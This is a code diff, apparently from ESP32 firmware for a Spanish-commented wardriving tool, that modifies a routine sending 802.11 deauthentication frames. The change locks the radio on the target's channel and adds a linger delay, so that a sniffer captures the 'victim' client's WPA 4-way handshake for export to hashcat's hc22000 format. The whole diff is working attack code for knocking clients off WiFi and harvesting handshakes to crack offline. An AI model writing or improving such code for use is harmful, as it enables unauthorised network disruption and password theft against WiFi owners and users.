@@ -107,12 +107,10 @@ void deauth_tx_service(deauth_cycle_stats_t *out)
         /* Canal válido en 2.4 GHz (1-14) o 5 GHz (36-177, paso 4). En 5 GHz
          * el canal secundario se deduce del primario (HT40/80), así que se
          * pasa siempre WIFI_SECOND_CHAN_NONE. */
-        if (req.channel >= 1 && req.channel <= 177) {
-            esp_err_t err = esp_wifi_set_channel(req.channel, WIFI_SECOND_CHAN_NONE);
-            if (err != ESP_OK) {
-                ESP_LOGW(TAG, "set_channel(%u): %s", req.channel, esp_err_to_name(err));
-            }
-        }
+        /* Fijar la radio en el canal del objetivo y bloquear tanto la
+         * reconexión al hotspot como el barrido del scanner: si la radio se
+         * mueve antes de que la víctima reasocie, el handshake se pierde. */
+        wifi_mgr_lock_channel(req.channel);
 
         dot11_deauth_t trama = {
             .frame_ctrl = {0xC0, 0x00},
@@ -129,7 +127,7 @@ void deauth_tx_service(deauth_cycle_stats_t *out)
             if (esp_wifi_80211_tx(WIFI_IF_STA, &trama, sizeof(trama), false) == ESP_OK) {
                 enviadas++;
             }
-            vTaskDelay(pdMS_TO_TICKS(100)); /* Espaciado entre tramas. */
+            vTaskDelay(pdMS_TO_TICKS(CONFIG_WARDRIVE_DEAUTH_BURST_SPACING_MS));
         }
 
         s_last_burst_us = esp_timer_get_time();
@@ -144,10 +142,28 @@ void deauth_tx_service(deauth_cycle_stats_t *out)
                  (unsigned)enviadas, req.count, req.channel, req.reason,
                  s_total_frames, (unsigned)CONFIG_WARDRIVE_DEAUTH_MAX_TOTAL);
 
-        /* Restaurar el canal del hotspot si estábamos asociados (2.4 o 5 GHz). */
+        /*
+         * LINGER: permanecer en el canal del objetivo para que el sniffer
+         * promiscuo capture el 4-way handshake. Aquí está la clave: el cliente
+         * víctima tarda entre 10 y ~800 ms en reasociarse, así que si volvemos
+         * al hotspot inmediatamente los mensajes EAPOL M1/M2 se pierden y no
+         * hay ningún par que exportar a hc22000.
+         *
+         * Mientras dura el linger, wifi_mgr NO debe reconectar al hotspot
+         * (cambiaría el canal y abortaría la captura): lo bloqueamos antes de
+         * sintonizar y lo liberamos al restaurar.
+         */
+        ESP_LOGI(TAG, "Escuchando %d ms en ch %u para capturar el handshake...",
+                 CONFIG_WARDRIVE_DEAUTH_LINGER_MS, req.channel);
+        vTaskDelay(pdMS_TO_TICKS(CONFIG_WARDRIVE_DEAUTH_LINGER_MS));
+
+        /* Liberar el bloqueo: wifi_mgr podrá reconectar al hotspot (lo que
+         * devuelve la radio a su canal) y el scanner reanudar los barridos. */
+        wifi_mgr_unlock_channel();
         if (asociada && canal_actual >= 1) {
             esp_wifi_set_channel(canal_actual, segundo);
         }
+        wifi_mgr_resume_connect_after_scan();
         vTaskDelay(pdMS_TO_TICKS(50));
     }
 
